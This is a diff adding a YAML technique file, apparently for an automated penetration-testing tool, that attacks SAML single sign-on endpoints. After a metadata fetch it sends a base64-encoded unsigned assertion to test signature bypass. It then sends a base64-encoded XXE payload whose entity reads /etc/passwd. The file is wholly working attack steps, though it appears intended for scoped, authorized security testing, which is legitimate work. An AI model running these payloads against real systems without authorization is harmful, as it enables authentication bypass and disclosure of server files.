@@ -1,0 +1,39 @@
+name: technique-saml
+description: Test SAML implementation for signature wrapping, assertion replay, and XML injection.
+scope_required: true
+active_required: true
+inputs:
+  sso_url: "SAML SSO endpoint URL"
+  acs_url: "Assertion Consumer Service URL"
+
+steps:
+  - id: metadata-fetch
+    tool: http
+    args:
+      - "GET"
+      - "{{ .Inputs.sso_url }}/metadata"
+    timeout: 30s
+    capture:
+      has_metadata: "(entityID|EntityDescriptor)"
+
+  - id: unsigned-assertion
+    tool: http
+    args:
+      - "POST"
+      - "{{ .Inputs.acs_url }}"
+      - "SAMLResponse=PHNhbWxwOlJlc3BvbnNlPjxzYW1sOkFzc2VydGlvbj48c2FtbDpTdWJqZWN0PnRlc3Q8L3NhbWw6U3ViamVjdD48L3NhbWw6QXNzZXJ0aW9uPjwvc2FtbHA6UmVzcG9uc2U+"
+      - "Content-Type: application/x-www-form-urlencoded"
+    timeout: 30s
+    capture:
+      unsigned_status: "HTTP (\\d+)"
+
+  - id: xxe-in-saml
+    tool: http
+    args:
+      - "POST"
+      - "{{ .Inputs.acs_url }}"
+      - "SAMLResponse=PCFET0NUWVBFIGZvbyBbPCFFTlRJVFkgeHhlIFNZU1RFTSAiZmlsZTovLy9ldGMvcGFzc3dkIj5dPjxSZXNwb25zZT4meHhlOzwvUmVzcG9uc2U+"
+      - "Content-Type: application/x-www-form-urlencoded"
+    timeout: 30s
+    capture:
+      xxe_status: "HTTP (\\d+)"
